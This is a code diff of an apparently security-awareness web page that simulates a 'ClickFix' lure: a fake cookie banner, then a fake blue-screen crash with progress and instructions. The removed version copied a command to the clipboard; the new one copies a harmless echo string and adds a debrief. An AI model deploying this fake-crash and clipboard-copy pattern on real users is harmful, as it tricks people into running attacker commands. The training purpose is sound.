-          progress += Math.floor(Math.random() * 10) + 5; // Random increment
-          if (progress >= 100) {
-            progress = 100;
-            progressElement.textContent = progress;
-            clearInterval(interval);
-            setTimeout(() => {
-              bsodFinalInstructions.style.display = "block"; // Show instructions
-            }, 2000); // 2s after 100%
-          } else {
-            progressElement.textContent = progress;
-          }
-        }, 400 + Math.random() * 400); // Variable interval
+    function triggerBSOD() {
+      bsodOverlay.classList.add("visible");
+      let progress = 0;
+      progressElement.textContent = "0";
+      if (reducedMotion) {
+        progressElement.textContent = "100";
+        bsodFinalInstructions.classList.add("visible");
+        return;
       }
+      progressTimer = setInterval(() => {
+        progress += Math.floor(Math.random() * 14) + 8;
+        if (progress >= 100) {
+          progress = 100;
+          progressElement.textContent = "100";
+          clearInterval(progressTimer);
+          progressTimer = null;
+          setTimeout(() => {
+            bsodFinalInstructions.classList.add("visible");
+          }, 900);
+        } else {
+          progressElement.textContent = String(progress);
+        }
+      }, 360);
+    }
 
-      function handleCookieChoice(event) {
-        event.preventDefault(); // Prevent default button behavior if any
+    function handleCookieChoice(event) {
+      event.preventDefault();
+      cookieModal.classList.remove("visible");
+      backgroundContent.classList.remove("blurred");
+      applyingModal.classList.add("visible");
+      setTimeout(() => {
+        applyingModal.classList.remove("visible");
+        triggerBSOD();
+      }, reducedMotion ? 200 : 900);
+    }
 
-        // 1. Hide cookie modal
-        cookieModal.classList.remove("visible");
+    customizeBtn.addEventListener("click", handleCookieChoice);
+    acceptBtn.addEventListener("click", handleCookieChoice);
+    gdprLink.addEventListener("click", (event) => {
+      event.preventDefault();
+      openDebrief();
+    });
 
-        // 2. Unblur background
-        backgroundContent.classList.remove("blurred");
+    document.getElementById("bsod-debrief-btn").addEventListener("click", openDebrief);
+    document.getElementById("stopcode-link").addEventListener("click", openDebrief);
+    document.getElementById("reveal-clickfix-btn").addEventListener("click", openDebrief);
 
-        // 3. Show "Applying choices..." modal
-        applyingModal.classList.add("visible");
-
-        // 4. Wait 1 second, then hide "Applying" and trigger BSOD
-        setTimeout(() => {
-          applyingModal.classList.remove("visible");
-          triggerBSOD();
-        }, 1000); // 1-second delay for the intermediate step
+    safeCopyBtn.addEventListener("click", async () => {
+      try {
+        await navigator.clipboard.writeText(safeDemoCommand);
+        copyStatus.textContent = "Copied harmless demo echo string.";
+      } catch {
+        copyStatus.textContent = "Clipboard unavailable in this context (demo string only).";
       }
+    });
 
-      // --- Initial Setup ---
-      window.addEventListener("load", () => {
-        // Show cookie modal and blur background on load
-        cookieModal.classList.add("visible");
-        backgroundContent.classList.add("blurred");
-        bodyElement.style.overflow = "hidden"; // Prevent scrolling while modal is up
-      });
-
-      // --- Event Listeners ---
-      customizeBtn.addEventListener("click", handleCookieChoice);
-      acceptBtn.addEventListener("click", handleCookieChoice);
-
-      // Optional: Recopy command if user clicks the BSOD screen itself
-      bsodOverlay.addEventListener("click", copyCommandToClipboard);
-
-      // Handle potential fullscreen exit to ensure cursor/scroll is restored if BSOD is hidden
-      document.addEventListener("fullscreenchange", () => {
-        if (
-          !document.fullscreenElement &&
-          bsodOverlay.classList.contains("visible")
-        ) {
-          // Optional: Could try to re-request fullscreen or just accept windowed mode
-          console.log("Exited fullscreen while BSOD was visible.");
-        } else if (
-          !document.fullscreenElement &&
-          !bsodOverlay.classList.contains("visible")
-        ) {
-          // Restore body scroll if exiting fullscreen and BSOD is NOT visible
-          bodyElement.style.overflow = "";
-          bodyElement.style.backgroundColor = ""; // Restore original bg
-        }
-      });
-      document.addEventListener("webkitfullscreenchange", () => {
-        /* Safari */
-        if (
-          !document.webkitFullscreenElement &&
-          bsodOverlay.classList.contains("visible")
-        ) {
-          console.log("Exited fullscreen while BSOD was visible.");
-        } else if (
-          !document.webkitFullscreenElement &&
-          !bsodOverlay.classList.contains("visible")
-        ) {
-          bodyElement.style.overflow = "";
-          bodyElement.style.backgroundColor = "";
-        }
-      });
-      document.addEventListener("msfullscreenchange", () => {
-        /* IE11 */
-        if (
-          !document.msFullscreenElement &&
-          bsodOverlay.classList.contains("visible")
-        ) {
-          console.log("Exited fullscreen while BSOD was visible.");
-        } else if (
-          !document.msFullscreenElement &&
-          !bsodOverlay.classList.contains("visible")
-        ) {
-          bodyElement.style.overflow = "";
-          bodyElement.style.backgroundColor = "";
-        }
-      });
-    </script>
-  </body>
+    closeDebriefBtn.addEventListener("click", closeDebrief);
+    replayBtn.addEventListener("click", resetSimulation);
+    debriefModal.addEventListener("click", (event) => {
+      if (event.target === debriefModal) closeDebrief();
+    });
+    document.addEventListener("keydown", (event) => {
+      if (event.key !== "Escape") return;
+      if (debriefModal.classList.contains("open")) {
+        closeDebrief();
+      } else if (bsodOverlay.classList.contains("visible")) {
+        openDebrief();
+      }
+    });
+  </script>
   <script src="/tetapux/disclaimer.js" async></script>
+</body>
 </html>
